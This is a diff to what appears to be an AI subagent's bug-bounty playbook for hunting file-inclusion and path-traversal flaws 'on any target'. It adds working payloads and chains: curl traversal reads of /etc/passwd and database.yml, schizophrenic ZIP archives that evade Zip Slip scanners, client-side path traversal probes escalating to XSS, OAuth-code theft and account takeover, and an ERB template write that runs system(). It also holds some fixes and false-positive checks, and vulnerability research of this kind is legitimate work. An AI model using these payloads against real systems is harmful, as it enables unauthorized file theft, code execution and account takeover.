@@ -1,5 +1,5 @@
 ---
-description: "Hunt Local File Inclusion (LFI), Remote File Inclusion (RFI), and Path Traversal — /etc/passwd read, log poisoning to RCE, PHP wrappers, zip:// and phar:// chains, zip-slip and package-registry writes, appliance CVE gadgets (Cisco/Pulse/Jira/Grafana), client-side downloader sinks (curl file://, -o/-O -J, --config), ML model-path deserialization, traversal read/write/delete. Use when hunting file-include or path-traversal bugs on any target."
+description: "Hunt Local File Inclusion (LFI), Remote File Inclusion (RFI), and Path Traversal — /etc/passwd read, log poisoning to RCE, PHP wrappers, zip:// and phar:// chains, zip-slip and package-registry writes, schizophrenic-ZIP validate-then-extract parser-differential (Zip Slip scanner bypass), appliance CVE gadgets (Cisco/Pulse/Jira/Grafana), client-side downloader sinks (curl file://, -o/-O -J, --config), client-side path traversal (CSPT: browser-built fetch paths, backslash/%5c separators, double-encoding, response spoofing → XSS/ATO), ML model-path deserialization, traversal read/write/delete. Use when hunting file-include or path-traversal bugs on any target."
 mode: subagent
 permission:
   read: allow
@@ -142,11 +142,13 @@ LFI bugs that reach RCE are Critical. File-read-only is High when it exposes sec
 - **PHP wrappers → source code** — `php://filter/convert.base64-encode/resource=index.php` leaks full source
 - **phar:// deserialization** — upload a crafted PHAR via any upload endpoint, trigger with phar:///uploads/evil.jpg
 - **zip-slip write → app-code overwrite → RCE** — a zip/tar extraction that normalizes entries then writes outside the target dir lets you drop a `.php` into the webroot or overwrite a library class (#205481, #765291, #316713)
+- **Schizophrenic ZIP → Zip Slip past a pre-extraction scanner** — a semi-sequential flow that lists/validates entries with one ZIP parser then extracts with a different one can be defeated by an archive whose parsers disagree: the scanner sees only safe entries while the extractor sees the traversal entry (ZipFile vs ZipInputStream, Zip::File vs Zip::InputStream, unzipper.Open vs Extract, Rust zip 0.6 `file_names()` vs `by_index()`) → write outside the target dir even though the scanner explicitly checks for `..`
 - **Package-registry write traversal → SSH** — a Maven/NuGet registry that concatenates untrusted package-name/version metadata into a filesystem path lets you write `.ssh/authorized_keys` as the service user → shell (#733072, #822262)
 - **Rails ActiveStorage key traversal** — a signed blob `key` field that lands in `File.join(root, folder_for(key), key)` with no sanitization = arbitrary write → ERB-template RCE / cron / authorized_keys (#2334455, #3580511)
 - **ML inference model-path + deserialization** — `version`/`trained_at` params interpolated into a model dir path that feeds `AutoTokenizer.from_pretrained` → joblib/pickle RCE when an attacker can plant a file (#2032778)
 - **Appliance CVE gadgets (pre-auth file read)** — Cisco ASA `+CSCOU+/+CSCOE+` and `+CSCOT+`, Pulse Secure `dana-na`, Grafana `public/plugins/`, Jira `/_/;/`, Jolokia `compilerDirectivesAdd` are mass-checkable fingerprints (#622864, #671857, #1415820, #1369288, #2778380)
 - **Client-side downloader sinks** — when an app/script builds a URL an attacker controls, curl `file://`, `-o ../path`, `-O -J` Content-Disposition filenames, `--config`, and glob-range `f[h-j]le://` scheme smuggling all become arbitrary-file-read/write primitives (#3226502, #3120987, #3408126, #3418646, #1566462)
+- **Client-Side Path Traversal (CSPT) → spoofed response → XSS/ATO** — an SPA joins a user segment into a fetch path and strips `/` but not `\`: `id=..\..\..\pwn` walks out of the API prefix so the client requests and renders attacker-controlled JSON; variants: `%5c..%5c` (prefix regex checks decode AFTER the check), double-encoded `%252e%252e%252f`, `%23` fragment truncation hiding the tail. Impact ladder: response spoof (NFT/price/profile) → field XSS (innerHTML title, `javascript:` href) → ATO / OAuth-code theft ($888–$8k reports)
 
 ---
 
@@ -166,6 +168,8 @@ LFI bugs that reach RCE are Critical. File-read-only is High when it exposes sec
 ?editorImpl=                  # editor backend include (#217344)
 ?metric= ?m= ?period=         # RRD/asset read params with suffix append (#492767)
 ?image_temp= ?avatar_filename= # image/save + delete sinks (#1081878, #149212)
+/nft/{address}/{itemId} /users/{username} /assets/<seg>  # client-route segments fed into fetch (CSPT candidates)
+?asset_path= ?custom=           # JSON asset-path field checked by regex then fetched (CSPT)
 ```
 
 ### Header Signals
@@ -200,6 +204,8 @@ LFI bugs that reach RCE are Critical. File-read-only is High when it exposes sec
 | Headless renderers (PhantomJS/puppeteer PDF) | injected script reads `file:///etc/passwd` (#360727) |
 | WebSocket inspector channels | `live_reload` file-overwrite → DLL planting (#2995025) |
 | Build/CI artifact copy | copy-follows-symlink across container→host boundary (#694181, #697055) |
+| ZIP upload endpoint that scans entries THEN extracts (semi-sequential flow) | schizophrenic ZIP parser differential — scanner's parser and extractor disagree on entry set; order of entries matters (test both valid-first and traversal-first variants). Known disagreeing pairs: Java `ZipFile` vs `ZipInputStream` (java.util.zip), Ruby `Zip::File` vs `Zip::InputStream` (rubyzip), Node `unzipper.Open.file` vs `unzipper.Extract`, Rust zip 0.6 `file_names()` vs `by_index()` |
+| SPA fetch built from a route/param (`fetch(\`api/.../${id}\`)`) | CSPT — sanitizer strips `/` only, so `..\` / `%5c` escapes the API prefix → response spoof → XSS/ATO; probe `id=..\..\..\pwn`, `%5c..%5c`, `%252e` double-encode, `%23` truncation |
 
 ---
 
@@ -284,6 +290,41 @@ http://host:8081/#/viewer/..%2f..%2fetc/passwd
 # Tilde-prefix expansion (curl/SFTP URL path builders) (#1892351)
 sftp://host/~a../other/file     # ~a.. is NOT treated as parent-dir by sanitizers
 ```
+
+### Phase 2b — Framework template/view-path traversal (implicit render)
+
+Convention-over-configuration: the framework maps a route segment or view name onto a
+filesystem path with its OWN file ops (Rails implicit render, Laravel `view()`,
+Django/Flask template names) — bypassing web-server path filters. Wildcard routes
+(`*action`, catch-all `{*path}`) turn a URL segment into a template path (CVE-2014-0130).
+
+```bash
+# Rails wildcard *action: get '/pages/*action', controller: 'pages'  (no action methods = implicit render)
+curl -i "https://target/pages/test"                       # baseline
+curl -i --path-as-is "https://target/pages/../test"
+curl -i --path-as-is "https://target/pages/../../../../etc/passwd"      # → app/views/pages/../../../../etc/passwd
+curl -i --path-as-is "https://target/help/../../../../config/database.yml"
+# look for: 200-vs-404-vs-500 diffs, file content in body, stack traces leaking view search paths,
+#           longer/variable response times on deeper paths (filesystem lookups)
+
+# Golden test — the error itself confirms wildcard + traversal + implicit render:
+curl -i --path-as-is "https://target/pages/../../../../etc/passwd" | grep -i "missing template\|passwd"
+#   "ActionView::MissingTemplate: Missing template pages/../../../../etc/passwd" → all three true
+#   file contents in body → disclosed
+#   "No route matches" → explicit routes only (no wildcard → CVE-2014-0130 N/A)
+
+# Wildcard vs explicit behavior: /pages/totally_fake_action → "Template is missing"/500 (tries to
+#   render) vs instant 404 that never mentions "template". Common wildcard endpoints to fuzz first:
+#   /render/  /pages/  /docs/  /help/  /content/  /api/  /admin/
+
+# Laravel dynamic view(): GET /page/../../config/app → "View [...] not found" / Illuminate\View\ViewException
+# Django dynamic template_name → TemplateDoesNotExist error page; Flask → Werkzeug debugger / error pages
+```
+
+The read half lands in config/DB files. The same route is also the trigger half for a
+written template: plant evil `.erb`/`.blade.php` through any write primitive, traverse to
+it via the wildcard, framework executes it → RCE (see hunt-rce "Framework
+template/view-resolution write → RCE").
 
 ### Phase 3 — PHP Wrappers
 ```bash
@@ -378,6 +419,15 @@ autoload.php?src=/etc/passwd
 POST /index.php/apps/extract/ajax/extractHere.php
 nameOfFile=../../../../../../mnt/ncdata/<user>/files/x.zip&directory=/../../../../var/www/nextcloud/apps/files/lib&external=0
 
+# Schizophrenic ZIP past a pre-extraction scanner — two entries, parsers disagree:
+#   entry 1: VALIDVALIDVALID.txt        (what the scanner's parser sees)
+#   entry 2: ../../../../../tmp/pwned   (what the extractor sees)
+# Build with hexedit on the "Yet another ZIP trick" sample, or craft entry-set
+# divergence manually; test BOTH orders (valid-first AND traversal-first) because
+# which entry the scanner omits depends on the parser pair (ZipFile omits the
+# second entry; unzipper.Open.file may omit differently).
+# Scanner confirmed safe on simple_zipslip.zip => NOT safe; retest with schizophrenic zips.
+
 # Rails ActiveStorage key traversal — arbitrary write then ERB RCE (#2334455, #3580511)
 # forge MessageVerifier token with key ../app/views/users/show.text.erb, body <% system('date') %>
 # or attach with a user-controlled key:
@@ -431,6 +481,35 @@ curl "ftp://host/dir//%2e%2e/testdir"
 # PROPFIND href /dav/files/user/../.bash_profile → sync client writes ~/.bash_profile
 ```
 
+### Phase 8b — Client-Side Path Traversal (CSPT)
+
+The client builds a fetch URL from a path/query segment. Sanitizers and prefix
+regexes check `/` (sometimes before decode); the URL parser also honors `\`.
+
+```bash
+# 1) backslash escape — URL parsers treat \ as / so the fetch leaves the API prefix
+?id=..\..\..\pwn                  # Opera cashback: id strips / but not \ → GET /pwn
+/nft/0xdead/..\..\..\collections  # client-route segment walks into /collections/...
+
+# 2) prefix regex decoded AFTER the check (host allowlist + ^/assets/)
+custom={"asset_path":"/renwa/..%2frobots.txt"}   # passes regex, escapes the prefix
+
+# 3) double-encode — client/bundler decodes twice
+?asset=%252e%252e%252f%252e%252e%252frenwa        # Reverb: escapes API base URL
+
+# 4) fragment truncation — %23 cuts the fetch path; tail never reaches the server
+/users/%5C..%5Ctest_path%23hidden/details         # spoofed profile detail JSON
+
+# 5) serve the fake object from the same origin: uploaded attachment JSON, JSONP,
+#    ?format=json, static-host uploads — then check unsanitized fields for XSS:
+#    title → innerHTML, skills[].externalUrl → href ("javascript:..."), price/link
+```
+
+Detection: proxy/DevTools — outgoing request path no longer starts with the intended
+API/asset prefix, and the response body is attacker-influenced (uploaded JSON rendered
+as the API result). Chain CSPT with an open redirect when no same-origin JSON sink
+exists: traversal → first-party `link`/`redirect` → attacker JSON/JS.
+
 ### Phase 9 — Automation
 ```bash
 # wfuzz LFI fuzzing
@@ -454,6 +533,9 @@ curl -v --path-as-is http://host/../../../../../etc/passwd
 - **`/etc/passwd` 500s but `/etc/hosts.deny` (dotted file) 200s** → server appends `/index.html` to extension-less files; request files WITH a dot (#319003, #355501)
 - **Non-existent path returns a different error** → file-existence oracle for enumerating internal paths (#2168002, #174645)
 - **Image/asset endpoint + traversal → `.png`/`.md` suffix appended** → reach a real file that ends in that suffix (no null byte needed) (#492767, #895972)
+- **Outgoing client fetch path escapes the intended API/asset prefix** (DevTools/network tab) → CSPT; confirm the response is attacker-influenced (spoofed title/price/href), not just a 200
+- **Same-origin JSON sink** (uploaded attachment JSON, JSONP, static-host uploads) next to a traversal → fake the object the client expects → field-driven XSS / ATO
+- **`ActionView::MissingTemplate` error echoes the attacker path back** → wildcard `*action` route exists, traversal accepted, implicit render active (CVE-2014-0130); a quick "No route matches"/generic 404 that never says "template" = explicit routing, no wildcard. Same tells elsewhere: Laravel `View [...] not found` / `Illuminate\View\ViewException`, Django `TemplateDoesNotExist`
 
 ### Encoded dialect matrix (stack-dependent decode depth) (#820224)
 | Stack decode count | Payload |
@@ -476,6 +558,9 @@ curl -v --path-as-is http://host/../../../../../etc/passwd
 | `!` directory separator (JMX) | `compilerDirectivesAdd/!/etc!/passwd` (#2778380) |
 | `..././` re-derivation after strip-../ | `..././..././..././etc/passwd` (#329837) |
 | valid-prefix requirement — find a working file URL then append ../ | `download.php?filePathDownload=data_products/MISC/frida_cal/../../../../../../../../etc/passwd` (#1639364) |
+| CSPT — client/server strips `/` only | `id=..\..\..\pwn`, `%5c..%5c` (browser URL parser honors `\`) |
+| CSPT — prefix regex checked before decode | `..%2f` post-decode escape of `^/assets/`-style allowlist |
+| CSPT — fragment truncation | `%23` cuts the fetch path, hides the traversal tail (`%5C..%5Cpath%23...`) |
 
 ### Appliance CVE gadget table (pre-auth, mass-checkable)
 ```bash
@@ -554,6 +639,9 @@ C:\Users\Administrator\NTUser.dat   # reading it proves admin rights (RCE claim 
 14. **Unsanitized package/archive metadata as filesystem path** — package-registry name/version concatenated into filenames; zip entry names normalized without output-prefix verification (#733072, #822262, #205481, #316713)
 15. **Model-path interpolation + deserialization** — ML endpoints join version/datetime params into model dir paths that feed pickle/joblib loaders (#2032778)
 16. **Header-derived routing path** — dispatcher trusts `X-Original-URL`/`X-Rewrite-URL` for routing without validation (#59665)
+17. **Validate-then-extract with mismatched ZIP parsers (semi-sequential flow)** — Mechanism A lists/validates entries with one ZIP component, Mechanism B extracts with a different component; a schizophrenic ZIP makes them disagree on the entry set, so validation runs on entries that will not be extracted and vice versa (Java `ZipFile` vs `ZipInputStream`, Ruby `Zip::File` vs `Zip::InputStream`, Node `unzipper.Open.file` vs `unzipper.Extract`, Rust zip 0.6 `file_names()` vs `by_index()`; even two LLMs prompted for "list zip entries" produced the disagreeing methods). Fix: validate each entry's resolved path DURING extraction, immediately before writing — never before, in a separate pass (Android `newFile()` docs wording: "before extracting each entry")
+18. **Client-side path join with incomplete separator handling (CSPT)** — an SPA builds `fetch(\`api/.../${id}\`)` and removes `/` (or allowlists a path prefix before decoding); the URL parser honors `\`, so `..\` / `%5c` walk the request out of the API base. The response then comes from an attacker-influenceable same-origin sink (uploaded JSON, open-redirect hop) → spoofed object → XSS/ATO. Fix: reject `\\` and `..` before join, rebuild the URL from encoded segments, and verify the final path still starts with the intended prefix
+19. **Convention-over-configuration template resolution** — implicit render / view-engine search / auto-load maps an untrusted route segment or view name onto a filesystem path using framework file ops that bypass web-server filters; a wildcard route (`*action`, catch-all `{*path}`) weaponizes it (CVE-2014-0130). Without a wildcard the surface shrinks but does not reach zero: overwrite the exact expected template path (or modify an existing template) and the next render executes it (owned by hunt-rce "Framework template/view-resolution write → RCE")
 
 ---
 
@@ -576,6 +664,11 @@ C:\Users\Administrator\NTUser.dat   # reading it proves admin rights (RCE claim 
 | Slash-blocked filter | `!` separator (JMX), `~` tilde prefix, hash-route `#/viewer/`, `..\` (#2778380, #1892351, #296305) |
 | Normalizes on browser only | `curl --path-as-is` raw paths (#306607) |
 | Valid-prefix gate | find working file URL, append `../` after prefix (#1639364) |
+| Zip Slip pre-scan (validates entries BEFORE extraction) | schizophrenic ZIP: scanner's parser sees only safe entry, extractor sees the traversal entry — test both entry orders (valid-first, traversal-first) |
+| CSPT sanitizer strips `/` only | `id=..\..\..\pwn`, `%5c..%5c` — URL parsers treat `\` as `/` |
+| Allowlist regex on host + path (`^/assets/`) checked pre-decode | `..%2f` decoded after the check (Schoology `asset_path`) |
+| Client fetch path truncated at `#`/`?` | `%23` fragment hides the traversal tail from the server |
+| API-base join, no re-encode of segments | double-encoded `%252e%252e%252f` re-decoded by the client (Reverb) |
 
 ---
 
@@ -585,11 +678,14 @@ Before logging, prove the primitive with the strongest available response:
 - **Confirmed LFI (read)**: `/etc/passwd` or other target file content visible in response — or a WAF-blocked-but-readable file (hosts/.env/config.php)
 - **Confirmed LFI (write)**: file appears outside intended dir (verified via subsequent read or effect — cron ran, ERB rendered, SSH key accepted)
 - **Confirmed RCE**: `id` / `whoami` output visible, OR post-exploit artifact (authorized_keys entry, .php in webroot, cron job)
+- **Confirmed CSPT**: the outgoing client fetch demonstrably targets a path outside the intended prefix AND the rendered response is attacker-influenced (fake title/price/href visible in the DOM) — a 200 or a reflected traversal string alone is NOT proof
 
 **Stop conditions (false positives):**
 - 200 but body is a SPA shell / error page, not file content → NOT LFI
 - Traversal reflected but content is a 404/redirect page → retest with `--path-as-is` and alternate dialect before declaring
 - Permission-model sandbox blocking read/write → that IS the security feature; do not log as exploitable if the sandbox holds under all dialects
+- A Zip Slip scanner rejecting a simple `../../tmp/x` zip does NOT prove safety — retest with schizophrenic ZIPs in both entry orders before reporting "scanner works"
+- Traversal visible in the client URL but the response is unchanged/server-generated → spoofed-object check failed; not CSPT
 
 ---
 
@@ -602,6 +698,11 @@ Before logging, prove the primitive with the strongest available response:
 - **WordPress unzip_file zip-slip** — low-priv gallery plugin upload → `../../tmp/poc_file` extraction → write `.php` into DocumentRoot → RCE (CVE-2017-1001000, #205481)
 - **Node permission-model bypass** — `--allow-fs-read=/tmp/` defeated by `../` after prefix, Uint8Array args, or monkey-patched `path.resolve`/`Buffer.utf8Write` (#1952978, #2256167, #2434811)
 - **Cisco ASA CVE-2020-3452** — pre-auth read of `portal_inc.lua`/`session.js` on any AnyConnect portal (#936399, #1137321)
+- **Schizophrenic ZIP past a "secure" pre-scan flow** — scanner lists entries with `ZipFile`/`Zip::File`/`unzipper.Open.file`, throws on `..`, then a second component extracts; the crafted archive shows the scanner only `VALIDVALIDVALID.txt` while the extractor writes `../../../../../tmp/ZIPSLIPPWN` → Zip Slip RCE-equivalent write despite an explicit traversal check that demonstrably works on simple zips
+- **CSPT → XSS → OAuth ATO** — cashback promo app: `id` strips `/` but not `\` → `id=..\..\..\pwn` makes the browser fetch `/pwn`; chained with a server open redirect to serve attacker JSON → `innerHTML` XSS → privileged `opr:`/`chrome:` tab-URL access leaks the victim's OAuth authorization URL (state = attacker, code = victim) → account takeover ($8k)
+- **CSPT response spoof → `javascript:` href ATO** — profile route `/users/{username}` fetches `.../profile/{username}/details`; `%5C..%5C` + `%23` truncation swaps in an uploaded attachment JSON; `skills[].externalUrl` rendered as an href → click = ATO ($2k)
+- **CSPT past host+path regex → open redirect → stored XSS** — PDF `asset_path` regex (host + `^/assets/`) bypassed with `..%2f`, chains to a first-party open redirect serving attacker JS → email-change ATO with CSRF-token bypass ($888)
+- **NFT/price/link spoof** — client route `collections/{e}/assets/{t}` + double-encoded `%2f` escapes the API base; link auto-update bypassed with a second traversal → attacker JSON rendered with verified badges ($4k)
 
 ---
 
@@ -715,6 +816,12 @@ Before logging, prove the primitive with the strongest available response:
 - **H1 #2256167** — Node: `new TextEncoder().encode("/tmp/../etc/passwd")` produces a non-Buffer Uint8Array → `Buffer.isBuffer` gate bypassed → `../` never resolved.
 - **H1 #2434811** — Node: monkey-patch `Buffer.prototype.utf8Write` to swap the resolved path after the check → read outside allowed dirs.
 
+**Public research:**
+- **Disguises Zip Past Path Traversal** — Paweł Hałdrzyński, blog.isec.pl (blog.isec.pl/disguises-zip-past-path-traversal). Schizophrenic ZIP: an archive two parsers see differently, defeating semi-sequential Zip Slip protections that validate entries before (rather than during) extraction. Proven discrepancy pairs: Java `ZipFile().stream().toList()` vs `ZipInputStream` (java.util.zip — the same mismatch as Android's `newFile()` mitigation when applied in the wrong order); Ruby `Zip::File` vs `Zip::InputStream` (rubyzip); Node `unzipper.Open.file` vs `unzipper.Extract` (v0.8.12 demo); Rust zip crate 0.6 `file_names()` vs `by_index()` (fixed in 4.3.0) — where two LLMs prompted identically emitted the disagreeing methods (cascade discrepancy). Entry order matters: valid-first vs traversal-first archives probe which entry each parser omits. Origin concept: "Yet another ZIP trick" (schizophrenic file). Correct fix semantics (Android docs): verify the resolved target path *before extracting each entry*, inside the extraction loop.
+- **Client Side Path Traversal (CSPT) Bug Bounty Reports and Techniques** — Renwa, Medium (medium.com/@renwa/client-side-path-traversal-cspt-bug-bounty-reports-and-techniques-8ee6cd2e7ca1). Technique: a path param is sanitized for `/` (or a prefix regex runs before decode) while the URL parser also honors `\`, so `..\`, `%5c`, `%252e` escape a client-built fetch URL → the client renders a response the attacker influences (uploaded JSON / open-redirect hop). Case studies: Opera cashback `$8k` (backslash escape → `/pwn` fetch → open redirect → attacker JSON → innerHTML XSS → `opr:`/`chrome:` tab-URL OAuth-code theft); Reverb `$5k` (double-encoded `%252e%252e%2f` API-base escape → JSON-fake via nested `[]` params → unsanitized `title` XSS); Fandom api.php `$1k` (path-joined `addScript` URL → `../../../../` to static-host root → uploaded-file XSS); Fandom tabview `$1.25k` (open redirect via `Special:Redirect/file/` → CDN image with exiftool-injected HTML comment → `.html()` stored XSS); Schoology `$888` (`asset_path` host+`^/assets/` regex bypassed by `..%2f` → open redirect → JS → email-change ATO); Next.js NFT `$4k` (`%2f`/`%5c` decoded pre-fetch, second traversal defeats link auto-update → spoofed NFT/price/link); profile `$2k` (`%5C..%5C` + `%23` fragment truncation → attachment-JSON spoof → `javascript:` href ATO).
+
+- **Write Path Traversal to a RCE Art Department** — Diyan Apostolov, Critical Thinking - Bug Bounty Podcast (lab.ctbb.show/research/write-path-traversal-to-RCE-art-department). Rails wildcard `*action` + implicit render (CVE-2014-0130): file disclosure via `GET /pages/../../../../etc/passwd` and `GET /help/../../../../config/database.yml`; black-box detection suite (MissingTemplate fingerprint echoing the traversal, golden test `grep -i "missing template\|passwd"`, random-action Template-missing-vs-404 diff, timing by path depth, fuzz list `/render/ /pages/ /docs/ /help/ /content/`); cousin of H1 #3370's `Dir.glob` `\../` variant. Companion to his ASP.NET MVC View Engine search-pattern research (hunt-aspnet Phase 8). Note: without a wildcard the LFI-via-URL half disappears, but exact-template-path overwrite still yields RCE (hunt-rce).
+
 ### Basic traversal (covered-by-row family)
 - Basic `../../etc/passwd` / `--path-as-is` / `%2e%2e%2f` / `%252f` npm static-server reports — technique represented by Phase 2 + Bypass table. Covered-by-row: #1542734, #1888808, #229622, #232371, #296254, #296645, #309120, #309124, #310106, #310671, #310943, #311216, #311218, #312889, #312907, #312918, #319795, #330285, #333306, #342066, #355456, #357109, #358645, #383112, #384939, #403707, #403736, #411405, #432600, #507310, #509697, #569891, #569966, #570035, #570133, #579517, #579523, #581939, #686343, #690796, #790623, #790873, #951468.
 
@@ -743,9 +850,10 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`hunt-cmdi`** — A file-write primitive becomes command execution when you can write to an interpreted/auto-run location: cron.daily, `.bashrc`, `authorized_keys`, `initializers`, a PHP class the app loads. Chain primitive: GitLab Maven write → authorized_keys → SSH (#733072); page_caching → `.erb` template → ERB RCE (#519220).
 - **`hunt-deserialization`** — LFI into a path that feeds a deserializer is RCE: `phar://` triggers PHP object injection; ML model paths feeding `AutoTokenizer.from_pretrained`/`pickle.loads` deserialize attacker-dropped joblib/pickle files (#2032778). Grep for `phar://`-reachable uploads and model-load endpoints next to any LFI.
 - **`hunt-idor`** — Traversal-adjacent access controls: a file-DELETE LFI that unlinks another tenant's file (#1081878), or an app-proxy `../` escape crossing tenants (#869888), is a broken-access-control finding that escalates file-read to data theft.
-- **`hunt-xss`** — Traversal paths that get reflected unescaped into error/listing HTML become XSS sinks (directory listing echoing the raw `../<svg/onload=...>` path) — test traversal inputs for reflection as well as file read (#951468).
+- **`hunt-xss`** — Traversal paths that get reflected unescaped into error/listing HTML become XSS sinks (directory listing echoing the raw `../<svg/onload=...>` path) — test traversal inputs for reflection as well as file read (#951468). CSPT closes through XSS: a spoofed JSON object whose `title`/`href` fields are rendered unsafely is an XSS finding driven by traversal
+- **`hunt-open-redirect`** — CSPT usually needs a server hop to fetch attacker content: chain traversal → first-party `link`/`redirect`/`url` open redirect → attacker JSON/JS (Opera cashback, Schoology). Test every redirect param surfaced by a CSPT hit, and check whether the client re-fetches the redirect target rather than just navigating.
 - **`hunt-cache-poison`** — Cache-as-file-write and `/`-normalization collide with caching: attacker-controllable traversal URLs that render then get cached can poison pages; `..//` path normalization differences between cache-key and origin are a cache-poisoning angle.
-- **`security-arsenal`** — Reach for the LFI payload tree (dot-dot variants, PHP wrappers, `%00`, double-encode matrix, appliance gadget payloads) and `--path-as-is` reminder for raw-path testing.
+- **`security-arsenal`** — Reach for the LFI payload tree (dot-dot variants, PHP wrappers, `%00`, double-encode matrix, appliance gadget payloads) and `--path-as-is` reminder for raw-path testing. For archive extraction targets: simple zip-slip (`../../tmp/x` entry), Nextcloud-style dual traversal (`nameOfFile` + `directory`), and schizophrenic ZIP (valid entry + traversal entry, both orders) against validate-then-extract flows. For client-side fetch targets: CSPT probes (`id=..\..\..\pwn`, `%5c..%5c`, `%252e` double-encode, `%23` truncation) plus the response-spoof check — confirm the outgoing path escaped the prefix and the fake object rendered.
 - **`triage-validation`** — Apply the Reproducibility Gate: a WAF-blocked `/etc/passwd` that only works on `/etc/hosts` is real but limited (signature-based WAF) — report the strongest reproducible file read with the exact dialect that works; never log a browser-only-normalized path that fails under `curl --path-as-is`.
 
 ---
